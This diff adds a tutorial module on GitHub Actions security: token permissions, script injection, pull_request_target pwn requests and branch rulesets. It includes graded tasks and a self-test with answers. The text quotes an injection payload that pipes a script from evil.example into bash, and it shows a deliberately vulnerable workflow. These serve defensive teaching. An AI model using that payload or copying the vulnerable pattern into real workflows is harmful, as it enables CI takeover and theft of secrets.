@@ -1,0 +1,299 @@
+# Module 03: Permissions and security
+
+**Goal:** know what a workflow is allowed to do, who can influence it, and how attacks on CI actually happen, so you can design workflows that stay safe even when strangers open pull requests.
+
+**You will learn:** the `GITHUB_TOKEN` and `permissions`, script injection, why `pull_request_target` is dangerous and what to use instead, artifacts as untrusted input, and protecting a branch with a ruleset.
+
+**Tasks:** 03.1 ⭐ (10), 03.2 ⭐⭐⭐ (35), 03.3 ⭐⭐⭐ (35), 03.4 ⭐⭐ (20), then the self-test (up to 8 points).
+
+> From this module on, the CI hygiene check enforces three new rules on **all** your workflows, including the ones from modules 01 and 02. Your first PR here will need to update them. That is intended: in a real codebase, a new security standard applies to old code too.
+
+---
+
+## 1. Think like an attacker
+
+A CI system is attractive to attackers because it holds **credentials** (tokens, secrets, cloud keys) and **runs code** from many people. Almost every real-world CI compromise is one of these:
+
+1. **Script injection:** text an attacker controls (a PR title, a branch name) is pasted into a shell script and executed.
+2. **Pwn request:** a privileged workflow runs code from an untrusted PR.
+3. **Over-privileged token:** a token that can write everything turns a small bug into a full repository takeover.
+4. **Compromised dependency:** a third-party action or npm package is hijacked (module 07).
+
+The defences are boring and effective: least privilege, never execute untrusted input, and keep privileged and unprivileged work apart.
+
+📖 [Secure use reference](https://docs.github.com/en/actions/reference/security/secure-use), [Compromised runners](https://docs.github.com/en/actions/concepts/security/compromised-runners#potential-impact-of-a-compromised-runner)
+
+## 2. The `GITHUB_TOKEN`
+
+At the start of each job, GitHub creates a short-lived token for this repository, available as `${{ github.token }}` or `${{ secrets.GITHUB_TOKEN }}`. It expires when the job ends (24 hours at most). Actions such as `actions/checkout` use it automatically; the `gh` CLI reads it from the `GH_TOKEN` environment variable.
+
+### `permissions`
+
+What the token can do is set by `permissions`, per scope (`contents`, `pull-requests`, `issues`, `actions`, `checks`, `statuses`, `packages`, `id-token`, ...), each `read`, `write` or `none`.
+
+```yaml
+permissions: {}                 # top level: nothing at all by default
+
+jobs:
+  test:
+    permissions:
+      contents: read            # enough for checkout
+  comment:
+    permissions:
+      pull-requests: write      # this job, and only this job, may comment
+```
+
+Rules worth memorising:
+
+- If you set `permissions` at all, **every scope you do not list becomes `none`** (except `metadata`, which is always read).
+- Job-level `permissions` **replace** the top-level ones for that job; they do not merge.
+- The repository setting **Workflow permissions** decides the default when a workflow sets nothing. Keep it on **read**, and declare what you need in YAML, where reviewers can see it.
+- For PRs from forks, the token is read-only no matter what you ask for.
+
+### What the token cannot do
+
+Events caused by the `GITHUB_TOKEN` **do not start new workflow runs** (except `workflow_dispatch` and `repository_dispatch`; PRs created by it start runs that need manual approval). This prevents infinite loops: a bot that pushes with `GITHUB_TOKEN` does not re-trigger CI. It also means such pushes are never checked. Module 06 deals with this.
+
+📖 [About the GITHUB_TOKEN](https://docs.github.com/en/actions/concepts/security/github_token#about-the-github_token), [When GITHUB_TOKEN triggers workflow runs](https://docs.github.com/en/actions/concepts/security/github_token#when-github_token-triggers-workflow-runs), [`permissions`](https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#permissions), [Modifying the permissions for the GITHUB_TOKEN](https://docs.github.com/en/actions/tutorials/authenticate-with-github_token#modifying-the-permissions-for-the-github_token)
+
+## 3. Script injection
+
+You met the rule in module 01. Here is why it matters. Given
+
+```yaml
+- run: echo "Checking ${{ github.event.pull_request.title }}"
+```
+
+a PR titled `x"; curl -sSf https://evil.example/s | bash; echo "` produces this script, which bash happily runs:
+
+```bash
+echo "Checking x"; curl -sSf https://evil.example/s | bash; echo ""
+```
+
+That code runs with the job's token and every secret in its environment.
+
+**Untrusted** means: anything a person without write access can set. Titles and bodies of PRs, issues and comments, branch names (`github.head_ref`), commit messages and author names, review bodies. Numbers and SHAs are safe.
+
+The fix is always the same: let GitHub put the value in an **environment variable**, and let the shell read the variable, quoted.
+
+```yaml
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "Checking $TITLE"
+```
+
+The same applies to `actions/github-script`: `script:` is JavaScript source, and `"${{ github.event.pull_request.title }}"` inside it is JavaScript injection. Read `context.payload.pull_request.title` or `process.env.TITLE` instead.
+
+actionlint already warns about the most common cases; the course's hygiene check adds the rest.
+
+📖 [Script injections](https://docs.github.com/en/actions/concepts/security/script-injections#understanding-the-risk-of-script-injections), [Good practices for mitigating script injection attacks](https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks), [actions/github-script](https://github.com/actions/github-script)
+
+## 4. `pull_request_target` and pwn requests
+
+A common wish: "run the tests of every PR, including forks, and **comment** the result". Commenting needs a write token, fork PRs on `pull_request` do not get one, so people switch to `pull_request_target`, which has a write token and secrets. Then they check out the PR's code to test it:
+
+```yaml
+on: pull_request_target
+jobs:
+  test:
+    steps:
+      - uses: actions/checkout@v7
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}   # 💥 attacker's code
+      - run: npm install && npm test                      # 💥 runs it with write token + secrets
+```
+
+The attacker edits `package.json` so that `npm install` runs their script. Game over. This pattern has compromised large open-source projects; it is called a **pwn request**.
+
+Since v7, `actions/checkout` refuses to check out fork PR code in `pull_request_target` and `workflow_run` unless you set `allow-unsafe-pr-checkout: true`. That is a seatbelt, not a design: same-repository PRs, `git fetch`, or a downloaded tarball bypass it.
+
+### The safe design: split privileged and unprivileged work
+
+1. **Workflow A** on `pull_request`: no secrets, read-only token. Runs the untrusted code (tests). Saves results as an **artifact**.
+2. **Workflow B** on `workflow_run` (when A completes): runs on the default branch's code, with the write token it needs. Downloads A's artifact, **treats it as untrusted data** (validates every field), and comments. It never checks out or runs PR code.
+
+`workflow_run` only triggers from workflow files on the default branch, so you can only see B work after merging.
+
+When is `pull_request_target` fine? When the job never touches PR code: adding labels based on the PR's metadata, or a welcome comment.
+
+📖 [`pull_request_target`](https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request_target), [`workflow_run`](https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#workflow_run), [Mitigating the risks of untrusted code checkout](https://docs.github.com/en/actions/reference/security/secure-use#mitigating-the-risks-of-untrusted-code-checkout), [actions/checkout v7 notes](https://github.com/actions/checkout#checkout-v7), [actions/upload-artifact](https://github.com/actions/upload-artifact), [actions/download-artifact: downloading from other workflow runs](https://github.com/actions/download-artifact#download-artifacts-from-other-workflow-runs-or-repositories)
+
+## 5. Protecting branches with rulesets
+
+Checks only matter if they are **required**. A **ruleset** enforces rules on branches:
+
+| Rule | Effect |
+| --- | --- |
+| Restrict deletions | Nobody deletes the branch |
+| Block force pushes | History cannot be rewritten |
+| Require a pull request before merging | No direct pushes; optional required approvals |
+| Require status checks to pass | Named checks (job names, like `course-check`) must be green before merging |
+
+Each ruleset has an **enforcement status** (`active`, `evaluate` for dry runs on some plans, `disabled`) and a **bypass list**: roles, teams or GitHub Apps that may skip the rules. On github.com, rulesets work on public repositories for free, and on private ones with GitHub Pro, Team or Enterprise.
+
+Two practical traps:
+
+- **Required checks and path filters:** a required check whose workflow is skipped by `paths` never reports, and the PR waits forever. Required checks should always run (filter inside the job instead), or be skipped by `if`, which reports success.
+- **Bots:** once direct pushes are forbidden, a bot that pushes with `GITHUB_TOKEN` is blocked too. The clean fix is a **GitHub App** on the bypass list: the bot authenticates as the App. The course's progress bot supports exactly that, and task 03.4 sets it up. Module 06 explains the App token in depth.
+
+Rulesets can be exported as JSON and imported again, so you can review them like code.
+
+📖 [About rulesets](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets), [Available rules](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/available-rules-for-rulesets#require-status-checks-to-pass-before-merging), [Creating a ruleset](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/creating-rulesets-for-a-repository#creating-a-branch-or-tag-ruleset), [Granting bypass permissions](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/creating-rulesets-for-a-repository#granting-bypass-permissions-for-your-branch-or-tag-ruleset), [REST: rules for a branch](https://docs.github.com/en/rest/repos/rules#get-rules-for-a-branch)
+
+## 6. CI hygiene: new rules
+
+| Rule | What it requires |
+| --- | --- |
+| `explicit-permissions` | Every workflow has top-level `permissions` with read access at most: `{}`, `read-all`, or scopes set to `read`/`none`. Write scopes go on the job that needs them. |
+| `no-untrusted-in-run` | No untrusted expression (see section 3, plus `inputs.*`) inside `run:` or a `github-script` `script:`. |
+| `no-pwn-request` | Workflows on `pull_request_target` or `workflow_run` never check out PR code (`ref` from the PR head) and never set `allow-unsafe-pr-checkout`. |
+
+---
+
+## Tasks
+
+### 03.1 ⭐ Least-privilege GITHUB_TOKEN (10 points)
+
+1. Add top-level `permissions` to **every** workflow from modules 01 and 02. Most need only `contents: read`; `m01-manual.yml` does not even need that.
+2. Create `.github/workflows/m03-token.yml` on `pull_request` for `results`:
+   - top-level `permissions: {}`;
+   - one job `comment` with `pull-requests: write` and nothing else that writes, and no checkout (it does not need the code);
+   - it posts a "sticky" comment on the PR with `gh pr comment`: the first run creates it, later runs edit the same comment instead of adding new ones.
+
+The grader checks that the comment from `github-actions[bot]` exists.
+
+<details>
+<summary>Hint 1: gh in a workflow</summary>
+
+`gh` is preinstalled on GitHub-hosted runners. It needs `GH_TOKEN` in the environment, and without a checkout it does not know the repository: pass `--repo "$GITHUB_REPOSITORY"`. See `gh pr comment --help` for the flags that edit the last comment or create one if none exists.
+
+📖 [`gh pr comment`](https://cli.github.com/manual/gh_pr_comment), [Using GitHub CLI in workflows](https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/use-github-cli)
+</details>
+
+<details>
+<summary>Hint 2: how to see what a token is allowed to do</summary>
+
+Every job log starts with a **Set up job** section. Expand it and find **GITHUB_TOKEN Permissions**.
+</details>
+
+### 03.2 ⭐⭐⭐ Fix a script injection (35 points)
+
+[`vulnerable/m03-greet.yml`](vulnerable/m03-greet.yml) is a real-looking workflow with four injection points and a permission nobody uses. Copy it to `.github/workflows/m03-greet.yml` and fix it:
+
+- no untrusted expression inside any `run:` or `script:`; the PR title, body and branch reach the scripts through `env`;
+- the `github-script` step contains no `${{ }}` at all;
+- keep the behaviour: WIP warning, body line count, branch and title length in the summary;
+- remove the write permission.
+
+Then **attack your own fix**: give the PR a title containing a double quote and a command substitution, for example `[03.2] Fix "injection" $(whoami)`. The grader checks that the title contains `"` and `$(` and that the workflow passed. (Try the original file with that title on a throwaway branch if you are curious why.)
+
+<details>
+<summary>Hint 1: where to put env</summary>
+
+All four steps need some of the same values. A job-level `env:` keeps it short, but step-level `env:` gives each step only what it needs. Both pass the check.
+</details>
+
+<details>
+<summary>Hint 2: github-script</summary>
+
+The script receives a `context` object; `context.payload` is the event payload. Environment variables are in `process.env`.
+</details>
+
+<details>
+<summary>Hint 3: quoting</summary>
+
+`echo "$TITLE"` is safe. `echo $TITLE` is not an injection, but it splits on spaces and expands globs like `*`. Quote every variable.
+</details>
+
+### 03.3 ⭐⭐⭐ Fix a pwn request (35 points)
+
+[`vulnerable/pr-preview.yml`](vulnerable/pr-preview.yml) runs PR tests in `pull_request_target` with `write-all` and a secret. Do **not** install it. Replace it with the safe two-workflow design:
+
+**`.github/workflows/m03-pr-tests.yml`** (give it a `name`, for example `PR tests`):
+
+- only `pull_request` for `results`, read-only permissions;
+- runs `node --test` on [`playground/`](playground/);
+- writes the PR number and `passed`/`failed` to a file (JSON is fine) and uploads it with `actions/upload-artifact@v7`.
+
+**`.github/workflows/m03-pr-comment.yml`**:
+
+- `workflow_run` for the tests workflow (by its `name`), `types: [completed]`;
+- top-level permissions without write; one job with `actions: read` and `pull-requests: write`, running only if the triggering run came from a `pull_request` (or check its conclusion);
+- **no checkout**;
+- downloads the artifact with `actions/download-artifact@v8` (`run-id` and `github-token` are needed to reach another run's artifacts);
+- validates the PR number (digits only) and the result before using them, then comments.
+
+The grader checks both files and that the tests workflow passed. The comment workflow starts working after you merge (see section 4), so open any later PR to see it.
+
+<details>
+<summary>Hint 1: reading the artifact</summary>
+
+`jq` is preinstalled: `jq -r .pr result.json`. In bash, `[[ "$pr" =~ ^[0-9]+$ ]]` tests for digits only.
+</details>
+
+<details>
+<summary>Hint 2: why validate?</summary>
+
+Workflow A ran attacker-controlled code, so the attacker could have written anything into the artifact, including `1 --repo victim/repo` or a newline and another command.
+</details>
+
+### 03.4 ⭐⭐ Protect results with a ruleset (20 points)
+
+Make `course-check` actually required, without breaking the progress bot.
+
+1. **Create a GitHub App** for the bot: Settings (your account) → Developer settings → GitHub Apps → New. No webhook. Repository permissions: **Contents: Read and write**. Install it on this repository only.
+2. Store its **Client ID** as a repository **variable** `COURSE_BOT_CLIENT_ID`, and generate a **private key** and store the whole PEM as a repository **secret** `COURSE_BOT_PRIVATE_KEY`. The progress workflow picks them up automatically.
+3. **Create a branch ruleset** for `results`, enforcement **Active**, with: restrict deletions, block force pushes, require a pull request (0 approvals), require the status check `course-check`. Add your App to the **bypass list**.
+4. **Export** the ruleset (Settings → Rules → Rulesets → ⋯ → Export) and save it as [`playground/ruleset.json`](playground/) in your PR.
+
+The grader checks the exported JSON, that the rules are live on `results`, and that the App variable and secret exist. After merging, check that `PROGRESS.md` still updates.
+
+<details>
+<summary>Hint 1: creating the App</summary>
+
+📖 [Registering a GitHub App](https://docs.github.com/en/apps/creating-github-apps/registering-a-github-app/registering-a-github-app), [Installing your own GitHub App](https://docs.github.com/en/apps/using-github-apps/installing-your-own-github-app), [Managing private keys](https://docs.github.com/en/apps/creating-github-apps/authenticating-with-a-github-app/managing-private-keys-for-github-apps)
+</details>
+
+<details>
+<summary>Hint 2: course-check is not in the list of checks</summary>
+
+The ruleset UI suggests checks that ran recently. `course-check` is the job name in `course-check.yml`; type it in if it is not suggested.
+</details>
+
+<details>
+<summary>Hint 3: the bot stopped working</summary>
+
+Open the latest **Course progress** run. If the push was rejected, the App is not on the bypass list, is not installed on the repository, or lacks Contents write. If the token step was skipped, the variable is missing.
+</details>
+
+---
+
+## Self-test
+
+1. A workflow sets `permissions: { pull-requests: write }` at the top level. Can its jobs check out the repository?
+   <details><summary>Answer</summary>Every scope it does not list becomes `none`, including `contents`, so the token cannot read the code. Add `contents: read`, ideally on the job that checks out.</details>
+
+2. Which of these are safe to paste into `run:` directly: `github.event.pull_request.number`, `github.head_ref`, `github.sha`, `github.event.pull_request.body`?
+   <details><summary>Answer</summary>The number and the SHA. A branch name and a PR body are chosen by the PR author.</details>
+
+3. Why does `env:` stop script injection, when the same text ends up in the shell?
+   <details><summary>Answer</summary>With `${{ }}` in `run:`, the text becomes part of the **script source**. With `env:`, the script source is fixed and the text is only the **value** of a variable; quoted variable expansion never executes it.</details>
+
+4. What makes `pull_request_target` dangerous, and when is it acceptable?
+   <details><summary>Answer</summary>It runs with a write token and secrets even for fork PRs. It is dangerous when it checks out or executes PR code. It is acceptable for jobs that only read PR metadata, such as labelling.</details>
+
+5. In the two-workflow design, why must the `workflow_run` workflow validate the artifact?
+   <details><summary>Answer</summary>The artifact was produced by a job that ran untrusted code, so its content is attacker-controlled data, now handled by a privileged job.</details>
+
+6. A bot pushes a commit with `GITHUB_TOKEN`. Does your `push` workflow run on it? Why is it designed so?
+   <details><summary>Answer</summary>No. Events caused by `GITHUB_TOKEN` do not trigger workflows (except dispatch events), to prevent recursive runs.</details>
+
+7. Your required check's workflow has `paths: ['src/**']`. A PR changes only `README.md`. What happens?
+   <details><summary>Answer</summary>The workflow never runs, the required check never reports, and the PR cannot be merged. Always run required checks, or skip with a job `if` (which reports success).</details>
+
+8. After adding a ruleset that requires PRs, why might your bot need a GitHub App instead of `GITHUB_TOKEN`?
+   <details><summary>Answer</summary>Direct pushes are now blocked for everyone not on the bypass list. A GitHub App can be added to the bypass list; the built-in `GITHUB_TOKEN` cannot.</details>
+
+### Record your score
+
+Set `"03"` in [`progress/selftests.json`](../../progress/selftests.json) and open a PR titled `[03.quiz] Self-test`.
